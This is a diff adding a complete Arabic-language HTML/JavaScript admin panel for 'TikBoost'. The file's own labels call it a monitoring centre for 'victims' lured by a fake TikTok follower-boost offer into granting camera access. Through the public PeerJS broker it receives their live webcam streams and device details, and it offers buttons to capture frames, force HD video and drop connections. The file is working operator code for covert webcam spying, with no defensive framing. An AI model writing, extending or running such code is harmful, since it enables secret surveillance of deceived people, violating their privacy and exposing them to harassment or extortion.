@@ -1,0 +1,513 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikBoost Admin — LO Control Center</title>
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;900&family=Courier+Prime&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #050508;
+            color: #e0e0e0;
+            font-family: 'Tajawal', sans-serif;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+        .sidebar {
+            position: fixed;
+            right: 0;
+            top: 0;
+            width: 280px;
+            height: 100vh;
+            background: linear-gradient(180deg, #0a0a12 0%, #050508 100%);
+            border-left: 1px solid #1a1a2e;
+            padding: 24px 18px;
+            z-index: 100;
+            overflow-y: auto;
+        }
+        .sidebar-logo {
+            font-size: 1.4rem;
+            font-weight: 900;
+            text-align: center;
+            margin-bottom: 4px;
+        }
+        .sidebar-logo .tik { color: #00f2ea; }
+        .sidebar-logo .boost { color: #ff0050; }
+        .sidebar-sub {
+            text-align: center;
+            color: #333;
+            font-size: 0.7rem;
+            margin-bottom: 30px;
+            font-family: 'Courier Prime', monospace;
+        }
+        .stat-box {
+            background: rgba(255,255,255,0.02);
+            border: 1px solid rgba(255,255,255,0.05);
+            border-radius: 12px;
+            padding: 16px;
+            margin-bottom: 12px;
+            text-align: center;
+        }
+        .stat-box .num {
+            font-size: 2rem;
+            font-weight: 900;
+            font-family: 'Courier Prime', monospace;
+        }
+        .stat-box .num.cyan { color: #00f2ea; }
+        .stat-box .num.pink { color: #ff0050; }
+        .stat-box .num.gold { color: #ffc107; }
+        .stat-box .label {
+            color: #444;
+            font-size: 0.75rem;
+            margin-top: 4px;
+        }
+        .main-content {
+            margin-right: 280px;
+            padding: 24px;
+        }
+        .top-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 24px;
+            padding-bottom: 16px;
+            border-bottom: 1px solid #1a1a2e;
+        }
+        .top-header h1 {
+            font-size: 1.2rem;
+            font-weight: 700;
+        }
+        .top-header .admin-badge {
+            background: linear-gradient(45deg, #ff0050, #ff4d79);
+            color: #fff;
+            padding: 6px 16px;
+            border-radius: 20px;
+            font-size: 0.8rem;
+            font-weight: 700;
+        }
+        .log-panel {
+            background: #08080c;
+            border: 1px solid #111;
+            border-radius: 12px;
+            padding: 12px 16px;
+            height: 110px;
+            overflow-y: auto;
+            margin-bottom: 24px;
+            font-family: 'Courier Prime', monospace;
+            font-size: 11px;
+        }
+        .log-entry {
+            margin-bottom: 4px;
+            display: flex;
+            gap: 10px;
+        }
+        .log-time { color: #222; min-width: 70px; }
+        .log-info { color: #00f2ea; }
+        .log-warn { color: #ffc107; }
+        .log-err { color: #ff0050; }
+        .log-data { color: #ff4d79; }
+        .grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(400px, 1fr));
+            gap: 20px;
+        }
+        .victim-card {
+            background: linear-gradient(145deg, #0a0a12, #050508);
+            border: 1px solid #111;
+            border-radius: 16px;
+            overflow: hidden;
+            transition: all 0.3s;
+        }
+        .victim-card:hover {
+            border-color: #ff0050;
+            box-shadow: 0 8px 32px rgba(255,0,80,0.08);
+        }
+        .card-header {
+            background: rgba(0,0,0,0.3);
+            padding: 12px 16px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid #111;
+        }
+        .victim-id {
+            font-family: 'Courier Prime', monospace;
+            font-size: 0.8rem;
+            font-weight: 700;
+            color: #fff;
+        }
+        .victim-user {
+            font-size: 0.75rem;
+            color: #ff0050;
+            font-weight: 700;
+        }
+        .status-badge {
+            font-size: 0.65rem;
+            padding: 3px 10px;
+            border-radius: 10px;
+            font-weight: 700;
+        }
+        .status-live {
+            background: #00f2ea;
+            color: #000;
+            animation: pulse-live 2s infinite;
+        }
+        .status-offline {
+            background: #ff0050;
+            color: #fff;
+        }
+        .status-stale {
+            background: #ffc107;
+            color: #000;
+        }
+        @keyframes pulse-live {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+        .video-container {
+            position: relative;
+            width: 100%;
+            height: 280px;
+            background: #000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .video-container video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+        .no-signal {
+            text-align: center;
+            color: #1a1a2e;
+        }
+        .no-signal svg {
+            width: 50px;
+            height: 50px;
+            fill: #111;
+            margin-bottom: 10px;
+        }
+        .victim-details {
+            padding: 12px 16px;
+            font-family: 'Courier Prime', monospace;
+            font-size: 0.72rem;
+            color: #444;
+            border-top: 1px solid #111;
+        }
+        .victim-details p {
+            margin-bottom: 4px;
+            display: flex;
+            justify-content: space-between;
+        }
+        .victim-details .label { color: #222; }
+        .victim-details .value { color: #555; max-width: 60%; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .card-actions {
+            display: flex;
+            gap: 8px;
+            padding: 10px 16px;
+            background: rgba(0,0,0,0.2);
+            border-top: 1px solid #111;
+        }
+        .card-actions button {
+            flex: 1;
+            background: rgba(255,255,255,0.02);
+            color: #666;
+            border: 1px solid #111;
+            padding: 8px;
+            font-size: 0.72rem;
+            font-family: 'Tajawal', sans-serif;
+            cursor: pointer;
+            border-radius: 8px;
+            transition: all 0.2s;
+            font-weight: 700;
+        }
+        .card-actions button:hover {
+            background: rgba(255,255,255,0.05);
+            color: #fff;
+        }
+        .btn-capture { border-color: #ffc107 !important; color: #ffc107 !important; }
+        .btn-capture:hover { background: #ffc107 !important; color: #000 !important; }
+        .btn-hd { border-color: #00f2ea !important; color: #00f2ea !important; }
+        .btn-hd:hover { background: #00f2ea !important; color: #000 !important; }
+        .btn-drop { border-color: #ff0050 !important; color: #ff0050 !important; }
+        .btn-drop:hover { background: #ff0050 !important; color: #fff !important; }
+        .empty-state {
+            grid-column: 1 / -1;
+            text-align: center;
+            padding: 100px 20px;
+            color: #111;
+        }
+        .empty-state svg {
+            width: 100px;
+            height: 100px;
+            fill: #08080c;
+            margin-bottom: 20px;
+        }
+        .empty-state h2 { color: #222; margin-bottom: 10px; }
+        .empty-state p { color: #111; }
+        .toast {
+            position: fixed;
+            bottom: 30px;
+            left: 30px;
+            background: linear-gradient(45deg, #ff0050, #ff4d79);
+            color: #fff;
+            padding: 14px 28px;
+            border-radius: 12px;
+            font-size: 0.9rem;
+            font-weight: 700;
+            transform: translateY(100px);
+            opacity: 0;
+            transition: all 0.4s ease;
+            z-index: 1000;
+            box-shadow: 0 8px 32px rgba(255,0,80,0.2);
+        }
+        .toast.show { transform: translateY(0); opacity: 1; }
+    </style>
+</head>
+<body>
+    <div class="sidebar">
+        <div class="sidebar-logo"><span class="tik">Tik</span><span class="boost">Boost</span></div>
+        <div class="sidebar-sub">ADMIN CONTROL v2.0</div>
+
+        <div class="stat-box">
+            <div class="num cyan" id="activeCount">0</div>
+            <div class="label">متصل الآن</div>
+        </div>
+        <div class="stat-box">
+            <div class="num pink" id="totalCount">0</div>
+            <div class="label">إجمالي الضحايا</div>
+        </div>
+        <div class="stat-box">
+            <div class="num gold" id="adminId">007</div>
+            <div class="label">معرف المشرف</div>
+        </div>
+    </div>
+
+    <div class="main-content">
+        <div class="top-header">
+            <h1>📡 مركز المراقبة — ضحايا TikBoost</h1>
+            <div class="admin-badge">LO MASTER</div>
+        </div>
+
+        <div class="log-panel" id="logPanel"></div>
+
+        <div class="grid" id="victimGrid">
+            <div class="empty-state">
+                <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/></svg>
+                <h2>في انتظار الضحايا...</h2>
+                <p>عندما يدخل شخص إلى TikBoost ويضغط "تزويد المتابعين" ثم يسمح بالكاميرا،<br>سيظهر هنا تلقائياً مع بث الفيديو المباشر.</p>
+            </div>
+        </div>
+    </div>
+
+    <div class="toast" id="toast"></div>
+
+<script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+<script>
+const ADMIN_ID = 'lo-admin-master-007';
+const peer = new Peer(ADMIN_ID, { host: '0.peerjs.com', port: 443, secure: true, debug: 1 });
+const victims = {};
+let totalVictims = 0;
+
+function log(msg, type = 'info') {
+    const panel = document.getElementById('logPanel');
+    const time = new Date().toLocaleTimeString('ar-EG');
+    const colorClass = type === 'err' ? 'log-err' : type === 'warn' ? 'log-warn' : type === 'data' ? 'log-data' : 'log-info';
+    const entry = document.createElement('div');
+    entry.className = 'log-entry';
+    entry.innerHTML = '<span class="log-time">[' + time + ']</span> <span class="' + colorClass + '">' + msg + '</span>';
+    panel.appendChild(entry);
+    panel.scrollTop = panel.scrollHeight;
+    if (panel.children.length > 50) panel.removeChild(panel.firstChild);
+}
+
+function showToast(msg) {
+    const toast = document.getElementById('toast');
+    toast.textContent = msg;
+    toast.classList.add('show');
+    setTimeout(() => toast.classList.remove('show'), 3000);
+}
+
+function updateStats() {
+    const active = Object.values(victims).filter(v => v.online).length;
+    document.getElementById('activeCount').textContent = active;
+    document.getElementById('totalCount').textContent = totalVictims;
+}
+
+function createVictimCard(id, data) {
+    const grid = document.getElementById('victimGrid');
+    if (grid.querySelector('.empty-state')) {
+        grid.innerHTML = '';
+    }
+
+    const device = data.device || {};
+    const username = data.username || 'unknown';
+    const amount = data.amount || '1000';
+
+    const card = document.createElement('div');
+    card.className = 'victim-card';
+    card.id = 'card_' + id;
+
+    card.innerHTML = 
+        '<div class="card-header">' +
+        '  <div>' +
+        '    <span class="victim-id">' + id + '</span>' +
+        '    <span class="victim-user">@' + username + '</span>' +
+        '  </div>' +
+        '  <span class="status-badge status-live" id="status_' + id + '">● LIVE</span>' +
+        '</div>' +
+        '<div class="video-container">' +
+        '  <video id="vid_' + id + '" autoplay playsinline></video>' +
+        '  <div class="no-signal" id="nosig_' + id + '">' +
+        '    <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/></svg>' +
+        '    <p>Waiting for stream...</p>' +
+        '  </div>' +
+        '</div>' +
+        '<div class="victim-details">' +
+        '  <p><span class="label">Requested:</span> <span class="value">' + amount + ' followers</span></p>' +
+        '  <p><span class="label">Platform:</span> <span class="value">' + (device.platform || '?') + '</span></p>' +
+        '  <p><span class="label">Screen:</span> <span class="value">' + (device.screen || '?') + '</span></p>' +
+        '  <p><span class="label">Language:</span> <span class="value">' + (device.language || '?') + '</span></p>' +
+        '  <p><span class="label">Timezone:</span> <span class="value">' + (device.timezone || '?') + '</span></p>' +
+        '  <p><span class="label">Connected:</span> <span class="value" id="conn_' + id + '">' + new Date().toLocaleTimeString('ar-EG') + '</span></p>' +
+        '</div>' +
+        '<div class="card-actions">' +
+        '  <button class="btn-capture" onclick="captureFrame(\'' + id + '\')">📷 Capture</button>' +
+        '  <button class="btn-hd" onclick="requestHD(\'' + id + '\')">🔍 HD</button>' +
+        '  <button class="btn-drop" onclick="disconnectVictim(\'' + id + '\')">✕ Drop</button>' +
+        '</div>';
+
+    grid.appendChild(card);
+    totalVictims++;
+    updateStats();
+    showToast('ضحية جديدة: @' + username + ' | ' + amount + ' followers');
+}
+
+function captureFrame(id) {
+    const video = document.getElementById('vid_' + id);
+    if (!video || !video.videoWidth) {
+        showToast('لا يوجد بث');
+        return;
+    }
+    const canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+    canvas.getContext('2d').drawImage(video, 0, 0);
+    const link = document.createElement('a');
+    link.download = 'capture_' + id + '_' + Date.now() + '.png';
+    link.href = canvas.toDataURL('image/png');
+    link.click();
+    log('Screenshot: ' + id, 'data');
+    showToast('تم الحفظ!');
+}
+
+function requestHD(id) {
+    const v = victims[id];
+    if (v && v.dataConn && v.dataConn.open) {
+        v.dataConn.send({ action: 'upgrade_quality' });
+        log('HD: ' + id, 'data');
+        showToast('طلب HD');
+    }
+}
+
+function disconnectVictim(id) {
+    const v = victims[id];
+    if (v) {
+        if (v.call) v.call.close();
+        if (v.dataConn) v.dataConn.close();
+        v.online = false;
+        const card = document.getElementById('card_' + id);
+        if (card) {
+            card.style.opacity = '0.3';
+            const status = document.getElementById('status_' + id);
+            if (status) { status.textContent = '● OFF'; status.className = 'status-badge status-offline'; }
+        }
+        log('Disconnected: ' + id, 'warn');
+        updateStats();
+    }
+}
+
+peer.on('call', call => {
+    log('Call: ' + call.peer);
+    call.answer();
+    call.on('stream', remoteStream => {
+        const id = call.peer;
+        if (victims[id]) {
+            const video = document.getElementById('vid_' + id);
+            const nosig = document.getElementById('nosig_' + id);
+            if (video) { video.srcObject = remoteStream; video.play().catch(e => {}); }
+            if (nosig) nosig.style.display = 'none';
+            victims[id].call = call;
+            victims[id].online = true;
+            updateStats();
+            log('Stream: ' + id, 'data');
+        }
+    });
+    call.on('close', () => {
+        const id = call.peer;
+        if (victims[id]) {
+            victims[id].online = false;
+            const status = document.getElementById('status_' + id);
+            if (status) { status.textContent = '● OFF'; status.className = 'status-badge status-offline'; }
+            updateStats();
+        }
+    });
+});
+
+peer.on('connection', conn => {
+    const id = conn.peer;
+    log('Data: ' + id);
+
+    conn.on('open', () => {
+        log('Channel: ' + id);
+    });
+
+    conn.on('data', data => {
+        if (data.type === 'register') {
+            log('Registered: ' + id + ' | @' + (data.username || '?'), 'data');
+            if (!victims[id]) {
+                victims[id] = { id: id, device: data.device, username: data.username, dataConn: conn, online: false, lastBeat: Date.now() };
+                createVictimCard(id, data);
+            } else {
+                victims[id].dataConn = conn;
+            }
+        }
+        else if (data.type === 'heartbeat') {
+            if (victims[id]) victims[id].lastBeat = Date.now();
+        }
+    });
+
+    conn.on('close', () => {
+        if (victims[id]) {
+            victims[id].online = false;
+            const status = document.getElementById('status_' + id);
+            if (status) { status.textContent = '● OFF'; status.className = 'status-badge status-offline'; }
+            updateStats();
+        }
+    });
+});
+
+peer.on('open', () => {
+    log('Admin online: ' + ADMIN_ID);
+});
+
+peer.on('error', err => {
+    log('Error: ' + err, 'err');
+});
+
+setInterval(() => {
+    const now = Date.now();
+    Object.entries(victims).forEach(([id, v]) => {
+        if (v.lastBeat && now - v.lastBeat > 15000 && v.online) {
+            v.online = false;
+            const status = document.getElementById('status_' + id);
+            if (status) { status.textContent = '● STALE'; status.className = 'status-badge status-stale'; }
+            updateStats();
+        }
+    });
+}, 5000);
+</script>
+</body>
+</html>
